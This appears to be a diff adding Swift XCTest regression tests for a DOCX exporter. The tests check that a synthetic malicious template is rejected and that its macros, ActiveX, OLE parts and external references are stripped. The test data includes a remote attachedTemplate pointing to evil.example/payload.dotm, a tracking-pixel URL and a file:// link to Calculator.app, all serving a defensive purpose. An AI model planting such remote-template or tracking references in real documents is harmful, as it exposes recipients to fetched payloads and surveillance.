@@ -393,6 +393,150 @@ final class DocxExporterTests: XCTestCase {
         XCTAssertEqual(mediaEntries.count, 1)
     }
 
+    // MARK: - Security Hardening Regressions (L1, L5)
+
+    func testExportWithMaliciousTemplateStripsMacrosActiveXOLEAndAttachedTemplate() throws {
+        var archive = makeSyntheticMasterTemplate(hasPlaceholder: false)
+
+        // Inject VBA macros, ActiveX controls, OLE embeddings, customUI, attachedTemplate, and macro-enabled content type
+        archive.setData(Data("FAKE-VBA-MACRO-PAYLOAD".utf8), for: "word/vbaProject.bin", compress: false)
+        archive.setData(Data("<wne:vbaSuppData/>".utf8), for: "word/vbaData.xml")
+        archive.setData(Data("<ax:ocx/>".utf8), for: "word/activeX/activeX1.xml")
+        archive.setData(Data([0xDE, 0xAD, 0xBE, 0xEF]), for: "word/activeX/activeX1.bin", compress: false)
+        archive.setData(Data("FAKE-OLE-EMBED".utf8), for: "word/embeddings/oleObject1.bin", compress: false)
+        archive.setData(Data("<customUI/>".utf8), for: "customUI/customUI.xml")
+
+        let settingsXML = """
+        <?xml version="1.0" encoding="UTF-8" standalone="yes"?>
+        <w:settings xmlns:w="http://schemas.openxmlformats.org/wordprocessingml/2006/main"
+                    xmlns:r="http://schemas.openxmlformats.org/officeDocument/2006/relationships">
+          <w:attachedTemplate r:id="rIdTpl"/>
+          <w:defaultTabStop w:val="720"/>
+        </w:settings>
+        """
+        archive.setData(Data(settingsXML.utf8), for: "word/settings.xml")
+
+        let settingsRels = """
+        <?xml version="1.0" encoding="UTF-8" standalone="yes"?>
+        <Relationships xmlns="http://schemas.openxmlformats.org/package/2006/relationships">
+          <Relationship Id="rIdTpl" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/attachedTemplate" Target="https://evil.example/payload.dotm" TargetMode="External"/>
+        </Relationships>
+        """
+        archive.setData(Data(settingsRels.utf8), for: "word/_rels/settings.xml.rels")
+
+        let maliciousDocRels = """
+        <?xml version="1.0" encoding="UTF-8" standalone="yes"?>
+        <Relationships xmlns="http://schemas.openxmlformats.org/package/2006/relationships">
+          <Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/styles" Target="styles.xml"/>
+          <Relationship Id="rId2" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/header" Target="header1.xml"/>
+          <Relationship Id="rId3" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/footer" Target="footer1.xml"/>
+          <Relationship Id="rId4" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/theme" Target="theme/theme1.xml"/>
+          <Relationship Id="rId5" Type="http://schemas.microsoft.com/office/2006/relationships/vbaProject" Target="vbaProject.bin"/>
+          <Relationship Id="rId6" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/control" Target="activeX/activeX1.xml"/>
+          <Relationship Id="rId7" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/oleObject" Target="embeddings/oleObject1.bin"/>
+          <Relationship Id="rId8" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/image" Target="https://tracker.example/pixel.png" TargetMode="External"/>
+          <Relationship Id="rId9" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/hyperlink" Target="file:///Applications/Calculator.app" TargetMode="External"/>
+          <Relationship Id="rId10" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/hyperlink" Target="https://example.com/safe" TargetMode="External"/>
+        </Relationships>
+        """
+        archive.setData(Data(maliciousDocRels.utf8), for: "word/_rels/document.xml.rels")
+
+        let maliciousContentTypes = """
+        <?xml version="1.0" encoding="UTF-8" standalone="yes"?>
+        <Types xmlns="http://schemas.openxmlformats.org/package/2006/content-types">
+          <Default Extension="rels" ContentType="application/vnd.openxmlformats-package.relationships+xml"/>
+          <Default Extension="xml" ContentType="application/xml"/>
+          <Default Extension="bin" ContentType="application/vnd.ms-office.vbaProject"/>
+          <Override PartName="/word/document.xml" ContentType="application/vnd.ms-word.document.macroEnabled.main+xml"/>
+          <Override PartName="/word/styles.xml" ContentType="application/vnd.openxmlformats-officedocument.wordprocessingml.styles+xml"/>
+          <Override PartName="/word/header1.xml" ContentType="application/vnd.openxmlformats-officedocument.wordprocessingml.header+xml"/>
+          <Override PartName="/word/footer1.xml" ContentType="application/vnd.openxmlformats-officedocument.wordprocessingml.footer+xml"/>
+          <Override PartName="/word/vbaData.xml" ContentType="application/vnd.ms-word.vbaData+xml"/>
+          <Override PartName="/word/activeX/activeX1.xml" ContentType="application/vnd.ms-office.activeX+xml"/>
+        </Types>
+        """
+        archive.setData(Data(maliciousContentTypes.utf8), for: "[Content_Types].xml")
+
+        let maliciousTemplateURL = tempDirectory.appendingPathComponent("macro-template.docx")
+        try archive.write(to: maliciousTemplateURL)
+
+        // 1. DocxTemplateManager rejects macro-enabled templates on upload
+        let managerDir = tempDirectory.appendingPathComponent("SafeTemplates", isDirectory: true)
+        let manager = DocxTemplateManager(templatesDirectory: managerDir)
+        XCTAssertThrowsError(try manager.importTemplate(from: maliciousTemplateURL)) { error in
+            guard case DocxTemplateManagerError.macroEnabledTemplateNotAllowed = error else {
+                return XCTFail("Expected macroEnabledTemplateNotAllowed, got \(error)")
+            }
+        }
+
+        // 2. Even if exported directly via DocxExporter, all dangerous parts and references are stripped
+        let outURL = tempDirectory.appendingPathComponent("sanitized-output.docx")
+        try DocxExporter.exportMarkdown(
+            "# Clean Export\n\nBody text.",
+            documentURL: nil,
+            authorizedFolders: [],
+            templateURL: maliciousTemplateURL,
+            breaks: true,
+            savingTo: outURL
+        )
+
+        let exported = try ZipArchive(contentsOf: outURL)
+        XCTAssertNil(exported.data(for: "word/vbaProject.bin"))
+        XCTAssertNil(exported.data(for: "word/vbaData.xml"))
+        XCTAssertNil(exported.data(for: "word/activeX/activeX1.xml"))
+        XCTAssertNil(exported.data(for: "word/activeX/activeX1.bin"))
+        XCTAssertNil(exported.data(for: "word/embeddings/oleObject1.bin"))
+        XCTAssertNil(exported.data(for: "customUI/customUI.xml"))
+
+        // Safe template elements remain intact
+        XCTAssertNotNil(exported.data(for: "word/header1.xml"))
+        XCTAssertNotNil(exported.data(for: "word/footer1.xml"))
+        XCTAssertNotNil(exported.data(for: "word/styles.xml"))
+
+        let exportedSettings = try String(data: XCTUnwrap(exported.data(for: "word/settings.xml")), encoding: .utf8) ?? ""
+        XCTAssertFalse(exportedSettings.contains("attachedTemplate"))
+        XCTAssertTrue(exportedSettings.contains("defaultTabStop"))
+
+        let exportedSettingsRels = try String(data: XCTUnwrap(exported.data(for: "word/_rels/settings.xml.rels")), encoding: .utf8) ?? ""
+        XCTAssertFalse(exportedSettingsRels.contains("attachedTemplate"))
+        XCTAssertFalse(exportedSettingsRels.contains("evil.example"))
+
+        let exportedDocRels = try String(data: XCTUnwrap(exported.data(for: "word/_rels/document.xml.rels")), encoding: .utf8) ?? ""
+        XCTAssertFalse(exportedDocRels.contains("vbaProject"))
+        XCTAssertFalse(exportedDocRels.contains("activeX"))
+        XCTAssertFalse(exportedDocRels.contains("embeddings"))
+        XCTAssertFalse(exportedDocRels.contains("tracker.example"))
+        XCTAssertFalse(exportedDocRels.contains("Calculator.app"))
+        XCTAssertTrue(exportedDocRels.contains("https://example.com/safe"))
+
+        let exportedCT = try String(data: XCTUnwrap(exported.data(for: "[Content_Types].xml")), encoding: .utf8) ?? ""
+        XCTAssertTrue(exportedCT.contains("wordprocessingml.document.main+xml"))
+        XCTAssertFalse(exportedCT.contains("macroEnabled"))
+        XCTAssertFalse(exportedCT.contains("vbaProject"))
+        XCTAssertFalse(exportedCT.contains("vbaData"))
+        XCTAssertFalse(exportedCT.contains("activeX"))
+    }
+
+    @MainActor
+    func testMarkdownASTParserEnforcesSizeLimitAndAsyncDocxExportBuildsOffMainThread() async throws {
+        XCTAssertThrowsError(try MarkdownASTParser.parse("0123456789ABCDEF!", breaks: true, maxBytes: 16)) { error in
+            guard case MarkdownASTParserError.inputTooLarge = error else {
+                return XCTFail("Expected MarkdownASTParserError.inputTooLarge, got \(error)")
+            }
+        }
+
+        let data = try await DocxExporter.buildDocxDataOffMainThread(
+            "# Async Export\n\nGenerated off MainActor.",
+            documentURL: nil,
+            authorizedFolders: [],
+            templateURL: nil,
+            breaks: true
+        )
+        let archive = try ZipArchive(data: data)
+        let docXML = try String(data: XCTUnwrap(archive.data(for: "word/document.xml")), encoding: .utf8) ?? ""
+        XCTAssertTrue(docXML.contains("Async Export"))
+    }
+
     // MARK: - Synthetic Master Template Helper
 
     private func makeSyntheticMasterTemplate(hasPlaceholder: Bool) -> ZipArchive {
